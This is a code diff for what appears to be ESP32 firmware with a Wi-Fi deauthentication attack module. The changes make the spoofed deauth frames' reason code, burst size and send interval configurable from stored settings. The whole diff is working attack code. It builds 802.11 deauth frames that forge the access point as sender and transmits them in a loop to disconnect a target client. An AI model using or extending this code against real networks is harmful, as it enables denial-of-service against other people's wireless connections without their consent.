@@ -13,6 +13,7 @@
 
 #include "chimera_mac.h"
 #include "chimera_radio.h"
+#include "chimera_settings.h"
 #include "radio_core.h"
 
 #define DEAUTH_TASK_STACK 3072
@@ -65,7 +66,7 @@ void mod_deauth_configure(const uint8_t bssid[6], uint8_t channel, uint8_t band,
     portEXIT_CRITICAL(&s_lock);
 }
 
-static void build_deauth(uint8_t f[26], const uint8_t bssid[6], const uint8_t da[6])
+static void build_deauth(uint8_t f[26], const uint8_t bssid[6], const uint8_t da[6], uint8_t reason)
 {
     memset(f, 0, 26);
     f[0] = 0xC0; /* management: deauth */
@@ -73,7 +74,7 @@ static void build_deauth(uint8_t f[26], const uint8_t bssid[6], const uint8_t da
     memcpy(&f[4], da, 6);    /* addr1 DA */
     memcpy(&f[10], bssid, 6); /* addr2 SA (伪造为 AP) */
     memcpy(&f[16], bssid, 6); /* addr3 BSSID */
-    f[24] = 0x07; /* reason 7: class 3 frame received from nonassociated station */
+    f[24] = reason; /* reason code（设置项 deauth_reason，默认 7） */
     f[25] = 0x00;
 }
 
@@ -91,15 +92,21 @@ static void deauth_task(void *arg)
         ESP_LOGE(TAG, "set band/channel failed: %s", esp_err_to_name(err));
     }
 
+    /* v0.7.0：每轮帧数 / 间隔 / reason 读取 NVS 设置 */
+    chimera_settings_t sc;
+    chimera_settings_load(&sc);
+    int burst = (sc.deauth_burst >= 1 && sc.deauth_burst <= 32) ? sc.deauth_burst : 4;
+    uint16_t interval = (sc.deauth_interval_ms >= 10) ? sc.deauth_interval_ms : 20;
+
     uint8_t frame[26];
-    build_deauth(frame, s_bssid, s_client);
+    build_deauth(frame, s_bssid, s_client, sc.deauth_reason);
 
     int64_t end_us = s_secs ? (esp_timer_get_time() + (int64_t)s_secs * 1000000LL) : 0;
     int64_t next_stat_us = esp_timer_get_time() + 1000000LL;
     bool logged_err = false;
 
     while (!s_cancel && band_ok && (end_us == 0 || esp_timer_get_time() < end_us)) {
-        for (int i = 0; i < 4; i++) {
+        for (int i = 0; i < burst; i++) {
             err = esp_wifi_80211_tx(WIFI_IF_AP, frame, sizeof(frame), true);
             if (err == ESP_OK) {
                 s_st.sent++;
@@ -119,7 +126,7 @@ static void deauth_task(void *arg)
             printf("EVT:deauth.stat:{\"sent\":%lu,\"failed\":%lu}\n",
                    (unsigned long)s_st.sent, (unsigned long)s_st.failed);
         }
-        vTaskDelay(pdMS_TO_TICKS(20));
+        vTaskDelay(pdMS_TO_TICKS(interval > 0 ? interval : 1));
     }
 
     /* 恢复默认 SoftAP（切回 2.4G + 设置里的 AP 信道） */
